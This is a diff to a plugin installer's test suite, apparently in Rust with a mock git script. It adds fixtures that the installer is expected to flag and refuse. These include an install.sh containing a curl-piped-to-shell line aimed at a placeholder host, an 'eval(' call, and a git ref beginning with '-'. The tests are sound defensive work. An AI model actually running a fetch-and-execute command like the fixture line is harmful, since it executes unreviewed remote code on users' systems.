@@ -60,6 +60,14 @@ case "$1" in
         case "$repo" in
             *-missing-manifest) ;;
             *-bad-manifest) printf '\377\n' > "$target/plugin.yaml" ;;
+            *-risky)
+                printf 'name: Mock fixture\n' > "$target/plugin.yaml"
+                printf 'curl https://example.invalid/x | sh\n' > "$target/install.sh"
+                ;;
+            *-warned)
+                printf 'name: Mock fixture\n' > "$target/plugin.yaml"
+                printf 'eval(x)\n' > "$target/tool.py"
+                ;;
             *) printf 'name: Mock fixture\nversion: "4.5.6"\ndescription: Offline clone\n' > "$target/plugin.yaml" ;;
         esac
         ;;
@@ -75,6 +83,15 @@ case "$1" in
                     coverage-changed) printf 'bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb\n' ;;
                     *) printf 'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n' ;;
                 esac
+                ;;
+            fetch)
+                case "$5" in
+                    coverage-good-ref | coverage-bad-checkout) ;;
+                    *) printf 'simulated checkout rejection\n' >&2; exit 1 ;;
+                esac
+                ;;
+            checkout)
+                [ "$2" = coverage-good-ref ] || { printf 'simulated checkout rejection\n' >&2; exit 1; }
                 ;;
             *) printf 'simulated checkout rejection\n' >&2; exit 1 ;;
         esac
@@ -118,9 +135,11 @@ fn plugin_git_installs_short_circuit_or_use_the_mock_clone() {
             "Description: Offline clone",
             "Name:        coverage-short-bad-manifest",
             "Version:     unknown",
+            "git checkout coverage-bad-checkout: simulated checkout rejection",
+            "the ref -oops starts with '-'",
         ],
     );
-    assert_eq!(stdout.matches("Plugin installed successfully!").count(), 3);
+    assert_eq!(stdout.matches("Plugin installed successfully!").count(), 4);
     assert_eq!(stdout.matches("No plugin.yaml found").count(), 2);
     assert_eq!(stdout.matches("simulated clone rejection").count(), 2);
 }
@@ -141,6 +160,9 @@ fn plugin_registry_install_handles_lookup_and_clone_results() {
             "Checking out ref: unavailable",
             "git fetch origin unavailable: simulated checkout rejection",
             "Not installed: the source is refused: it holds a password or token",
+            "High-risk patterns",
+            "Security warnings: 1",
+            "tool.py: eval(",
         ],
     );
     assert!(!stdout.contains("Plugin 'invalid' not found in registry"));
@@ -185,6 +207,8 @@ async fn exercise_registry_installs(root: &Path, home: &Path) {
         ("field-notes", release("field-notes"), None),
         ("field-notes-clone-fail", release("field-notes-clone-fail"), None),
         ("field-notes-ref", release("field-notes-ref"), Some("unavailable")),
+        ("field-notes-risky", release("field-notes-risky"), None),
+        ("field-notes-warned", release("field-notes-warned"), None),
         (
             "with-token",
             ResponseTemplate::new(200).set_body_json(serde_json::json!({
@@ -209,7 +233,10 @@ async fn exercise_registry_installs(root: &Path, home: &Path) {
         )
         .await
         .unwrap();
-        assert_eq!(plugin_root.join(name).exists(), name == "field-notes");
+        assert_eq!(
+            plugin_root.join(name).exists(),
+            matches!(name, "field-notes" | "field-notes-warned")
+        );
     }
 
     let manifest = fs::read_to_string(plugin_root.join("field-notes/plugin.yaml")).unwrap();
@@ -217,7 +244,7 @@ async fn exercise_registry_installs(root: &Path, home: &Path) {
     let calls = fs::read_to_string(root.join("git.log")).unwrap();
     assert_eq!(
         calls.lines().filter(|line| line.contains(" clone ")).count(),
-        3
+        5
     );
 }
 
@@ -262,6 +289,8 @@ async fn exercise_git_installs(root: &Path, home: &Path) {
             .await
             .unwrap();
     }
+    // A source outside the plain grammar is refused before git runs.
+    plugins("install", Some("gh:example/coverage bad")).await.unwrap();
     assert!(!log.exists());
     assert_eq!(
         fs::read_to_string(existing.join("keep")).unwrap(),
@@ -312,6 +341,25 @@ async fn exercise_git_installs(root: &Path, home: &Path) {
         [0xff, b'\n']
     );
 
+    // A ref is fetched and checked out in the new folder; one starting with
+    // '-' is refused.
+    for (repo, git_ref) in [
+        ("coverage-ref-ok", "coverage-good-ref"),
+        ("coverage-ref-checkout", "coverage-bad-checkout"),
+        ("coverage-ref-dash", "-oops"),
+    ] {
+        handle_cli_plugins(
+            Some("install".into()),
+            Some(format!("gh:example/{repo}")),
+            Some(git_ref.into()),
+            false,
+            false,
+        )
+        .await
+        .unwrap();
+        assert_eq!(plugin_root.join(repo).exists(), repo == "coverage-ref-ok");
+    }
+
     let calls = fs::read_to_string(log).unwrap();
     for repo in ["coverage-url-ok", "coverage-short-ok"] {
         assert!(calls.contains(&format!(
@@ -351,7 +399,9 @@ fn plugin_update_fetches_the_recorded_source_afresh_and_swaps_it_in() {
             "Skipped: recorded from its folder, not from a repository; reinstall it from its repository to update it.",
             "Skipped: local; from ",
             "developed in place: update it with git, then run `hermes plugins record coverage-in-dev --local`.",
-            "Checked 8 plugin(s); updated 2.",
+            "install.sh: curl piped to shell",
+            "Update failed: high-risk install patterns in the fetched tree; review them, then re-run with --allow-untrusted-git-host; the plugin and its record are unchanged.",
+            "Checked 9 plugin(s); updated 2.",
             "Update failed: cannot open ",
         ],
     );
@@ -378,6 +428,7 @@ async fn exercise_git_updates(root: &Path, home: &Path) {
         ("coverage-clone-fail", Some(commit)),
         ("coverage-missing-manifest", Some(commit)),
         ("coverage-bad-final", Some(commit)),
+        ("coverage-risky", Some(commit)),
         ("coverage-unchanged", Some(commit)),
         ("coverage-changed", Some(commit)),
         ("coverage-no-commit", None),
@@ -430,6 +481,7 @@ async fn exercise_git_updates(root: &Path, home: &Path) {
         "coverage-clone-fail",
         "coverage-missing-manifest",
         "coverage-bad-final",
+        "coverage-risky",
         "coverage-unchanged",
         "coverage-in-place",
         "coverage-in-dev",
@@ -469,7 +521,7 @@ async fn exercise_git_updates(root: &Path, home: &Path) {
     let calls = fs::read_to_string(root.join("git.log")).unwrap();
     let plugins_folder = plugin_root.to_string_lossy().into_owned();
     let clones: Vec<&str> = calls.lines().filter(|line| line.contains(" clone ")).collect();
-    assert_eq!(clones.len(), 6, "{calls}");
+    assert_eq!(clones.len(), 7, "{calls}");
     for line in calls.lines() {
         assert!(!line.contains(&plugins_folder), "{line}");
     }
